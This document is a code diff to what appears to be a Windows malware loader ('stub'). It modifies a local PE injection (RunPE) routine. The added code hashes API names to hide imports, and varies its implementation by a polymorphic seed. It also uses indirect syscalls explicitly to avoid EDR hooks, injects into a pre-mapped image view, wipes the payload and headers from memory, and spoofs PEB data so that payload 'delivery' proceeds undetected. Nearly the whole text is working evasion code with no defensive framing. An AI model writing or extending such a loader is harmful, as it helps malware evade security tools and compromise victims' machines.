@@ -23,6 +23,7 @@
 #include "NtApi.h"
 #include "OpsecFlags.h"
 #include "..\Stub\ApiHashing.h"
+#include "..\Stub\Common.h"
 #include <winternl.h>
 
 /* Lazy-resolved via API hashing — keeping these out of the stub's static IAT
@@ -204,15 +205,27 @@ static FARPROC RunPE_GetExport(HMODULE hMod, const char* funcName) {
  * dynamically so only LoadLibraryW's address is touched, not imported. */
 typedef HMODULE (WINAPI *RunPE_pfnLoadLibW)(LPCWSTR);
 static HMODULE RunPE_LoadDll(const char* dllNameA) {
-    HMODULE hMod = RunPE_GetModule(dllNameA);
-    if (hMod) return hMod;
-    HMODULE hK32 = RunPE_GetModule("kernel32.dll");
+    HMODULE hK32 = GetModuleHandleH(g_Hash_kernel32);
     if (!hK32) return NULL;
-    RunPE_pfnLoadLibW pLLW = (RunPE_pfnLoadLibW)RunPE_GetExport(hK32, "LoadLibraryW");
+    RunPE_pfnLoadLibW pLLW = (RunPE_pfnLoadLibW)GetProcAddressH(hK32, g_Hash_LoadLibraryW);
     if (!pLLW) return NULL;
+
     WCHAR w[64]; int i = 0;
     while (dllNameA[i] && i < 63) { w[i] = (WCHAR)(unsigned char)dllNameA[i]; i++; }
     w[i] = L'\0';
+
+    /* The PEB lookup is authoritative in every variant; POLY_SEED only changes
+     * the implementation (wide hash vs. name walk). LoadLibraryW is the single
+     * fallback, never the first step — otherwise seeds 8-15 would resolve
+     * API-set forwarder targets that the other seeds cannot. */
+#if (POLY_SEED & 8)
+    HMODULE hMod = GetModuleHandleH(Djb2HashW(w));
+    if (!hMod) hMod = RunPE_GetModule(dllNameA);
+#else
+    HMODULE hMod = RunPE_GetModule(dllNameA);
+#endif
+    if (hMod) return hMod;
+
     return pLLW(w);
 }
 
@@ -243,8 +256,16 @@ static FARPROC FindExportByHash(PBYTE pBase, DWORD exportHash, DWORD seed) {
 
     for (DWORD i = 0; i < pExp->NumberOfNames; i++) {
         const char* pName = (const char*)(pBase + pNames[i]);
-        if (FixedDjb2A(pName, seed) == exportHash)
-            return (FARPROC)(pBase + pFunctions[pOrdinals[i]]);
+        if (FixedDjb2A(pName, seed) == exportHash) {
+            DWORD frva = pFunctions[pOrdinals[i]];
+            /* A forwarded export stores an RVA inside the export directory
+             * pointing at "MODULE.Function" text, not code. Follow it through
+             * the same bounded resolver used by RunPE_GetExportR. */
+            if (frva >= pExpDir->VirtualAddress &&
+                frva <  pExpDir->VirtualAddress + pExpDir->Size)
+                return RunPE_FollowForwarder(pBase, frva, 0);
+            return (FARPROC)(pBase + frva);
+        }
     }
     return NULL;
 }
@@ -409,10 +430,11 @@ static BOOL FixMemPermissions(PBYTE pPeBase, PIMAGE_NT_HEADERS pNtHdrs) {
         else if (bR)        dwProt = PAGE_READONLY;
 
         /* Reverting back to indirect Syscall to avoid EDR Hooks on VirtualProtect */
-        pNtProtectVirtualMemory((HANDLE)-1, &pAddr, &sSize, dwProt, &dwOld);
+        NTSTATUS st = pNtProtectVirtualMemory((HANDLE)-1, &pAddr, &sSize, dwProt, &dwOld);
+        if (!NT_SUCCESS(st)) g_OpsecDiag |= OPSEC_DIAG_PE_SECTION_PROT_FAIL;
     }
 
-    return TRUE;
+    return TRUE;   /* soft-fail: a failed section protect must not abort delivery */
 }
 
 
@@ -558,7 +580,7 @@ void RunPE_SetupConsole(DWORD opsecFlags) {
 /* ============================================================
  *  RunPE – main function: Local PE Injection
  * ============================================================ */
-DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed, LPCSTR pExportArg, void (*PreExecuteCb)(void), DWORD opsecFlags) {
+DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed, LPCSTR pExportArg, void (*PreExecuteCb)(void), DWORD opsecFlags, PVOID pPreMappedBase) {
     if (!pPeFile) return 101;
 
     /* 1. Validate geometry, then parse headers */
@@ -569,7 +591,6 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(pPeFile + pDos->e_lfanew);
 
     DWORD  sizeOfImage = pNt->OptionalHeader.SizeOfImage;
-    SIZE_T allocSize   = (SIZE_T)sizeOfImage;
 
     /* 1.5. Console for CUI payloads.  RunPE_SetupConsole is idempotent, so the
      * early call from Stub.cpp (before module stomping) wins when --show-console
@@ -577,22 +598,47 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     if (pNt->OptionalHeader.Subsystem == IMAGE_SUBSYSTEM_WINDOWS_CUI)
         RunPE_SetupConsole(opsecFlags);
 
-    /* 2. Allocate RW in OWN process */
-    PBYTE  pBase = NULL;
-    PVOID  pBaseVoid = NULL;
-    NTSTATUS status = pNtAllocateVirtualMemory(
-        (HANDLE)-1,   /* NtCurrentProcess() */
-        &pBaseVoid,
-        0,
-        &allocSize,
-        MEM_RESERVE | MEM_COMMIT,
-        PAGE_READWRITE
-    );
-    if (!NT_SUCCESS(status)) return (DWORD)status;
-    pBase = (PBYTE)pBaseVoid;
+    /* 2. Use the pre-mapped MEM_IMAGE view when supplied; otherwise allocate
+     *    RW in our own process. */
+    PBYTE pBase = NULL;
+    if (pPreMappedBase) {
+        pBase = (PBYTE)pPreMappedBase;
+    } else {
+        PVOID  pBaseVoid = NULL;
+        SIZE_T allocSize = (SIZE_T)sizeOfImage;
+        NTSTATUS status = pNtAllocateVirtualMemory(
+            (HANDLE)-1,   /* NtCurrentProcess() */
+            &pBaseVoid,
+            0,
+            &allocSize,
+            MEM_RESERVE | MEM_COMMIT,
+            PAGE_READWRITE
+        );
+        if (!NT_SUCCESS(status)) return (DWORD)status;
+        pBase = (PBYTE)pBaseVoid;
+    }
+
+    DWORD sizeOfHeaders = pNt->OptionalHeader.SizeOfHeaders;
+    if (pPreMappedBase) {
+        /* The host view carries host data where a private allocation would be
+         * zero: the headers and the .bss tail of every section. Zero exactly
+         * those ranges (not the whole image) to avoid COW-ing every page. */
+        memset(pBase, 0, sizeOfHeaders);
+        PIMAGE_SECTION_HEADER pZero = IMAGE_FIRST_SECTION(pNt);
+        for (WORD zi = 0; zi < pNt->FileHeader.NumberOfSections; zi++) {
+            DWORD raw  = pZero[zi].SizeOfRawData;
+            DWORD vsize = pZero[zi].Misc.VirtualSize;
+            if (vsize <= raw || pZero[zi].VirtualAddress >= sizeOfImage) continue;
+            DWORD avail = sizeOfImage - pZero[zi].VirtualAddress;
+            if (raw >= avail) continue;
+            DWORD off  = pZero[zi].VirtualAddress + raw;
+            DWORD tail = vsize - raw;
+            if (tail > sizeOfImage - off) tail = sizeOfImage - off;
+            if (tail) memset(pBase + off, 0, tail);
+        }
+    }
 
     /* 3. Copy PE headers */
-    DWORD sizeOfHeaders = pNt->OptionalHeader.SizeOfHeaders;
     memcpy(pBase, pPeFile, sizeOfHeaders);
 
     /* 4. Copy PE sections — clamped to SizeOfImage; the validator guarantees
@@ -680,12 +726,11 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     DWORD tlsDirRva           = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
     DWORD tlsDirSize          = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].Size;
 
-    /* No NtFreeVirtualMemory binding in the stub: NtFreeVirtualMemory is the
-     * same syscall as NtAllocateVirtualMemory with MEM_RELEASE. */
-    SIZE_T zeroSize = 0;
-    if (!NT_SUCCESS(pNtAllocateVirtualMemory((HANDLE)-1, &pScratch, 0, &zeroSize,
-                                             MEM_RELEASE, 0)))
-        memset(pScratch, 0, hdrCopy);   /* header copy only — the payload is gone */
+    /* Zero the header scratch before releasing it. The payload itself was
+     * already wiped from the source buffer; this is defense in depth. */
+    memset(pScratch, 0, hdrCopy);   /* header copy only — the payload is gone */
+    SIZE_T freeSize = 0;
+    pNtFreeVirtualMemory((HANDLE)-1, &pScratch, &freeSize, MEM_RELEASE);
 
     /* WE ARE DONE WITH SYSCALLS - CLEANUP OPSEC BEFORE HANDING OVER TO PAYLOAD */
     if (PreExecuteCb) PreExecuteCb();
@@ -710,6 +755,12 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     PPEB pPeb = (PPEB)__readfsdword(0x30);
 #endif
     pPeb->Reserved3[1] = pBase;
+
+    /* The main module's LDR entry keeps the packed image's DllBase/SizeOfImage.
+     * LdrpModuleBaseAddressIndex keys on those fields live, so rewriting them
+     * desyncs RtlPcToFileHeader / GetModuleHandleExW(FROM_ADDRESS). The names
+     * and ImagePathName/CommandLine are spoofed by Opsec_SpoofPeb; the payload
+     * base is exposed through PEB->ImageBaseAddress. */
 
     /* 12. Wipe PE headers from the mapped image (DLL payloads only).
      *
@@ -755,7 +806,9 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
         PVOID  pHdrBase = (PVOID)pBase;
         SIZE_T hdrSize  = (SIZE_T)sizeOfHeaders;
         DWORD  dwHdrOld = 0;
-        pNtProtectVirtualMemory((HANDLE)-1, &pHdrBase, &hdrSize, PAGE_READONLY, &dwHdrOld);
+        NTSTATUS hdrStatus =
+            pNtProtectVirtualMemory((HANDLE)-1, &pHdrBase, &hdrSize, PAGE_READONLY, &dwHdrOld);
+        if (!NT_SUCCESS(hdrStatus)) g_OpsecDiag |= OPSEC_DIAG_PE_HEADER_RO_FAIL;
 
         void (*pMain)(void) = (void (*)(void))(pBase + addressOfEntryPoint);
         pMain();
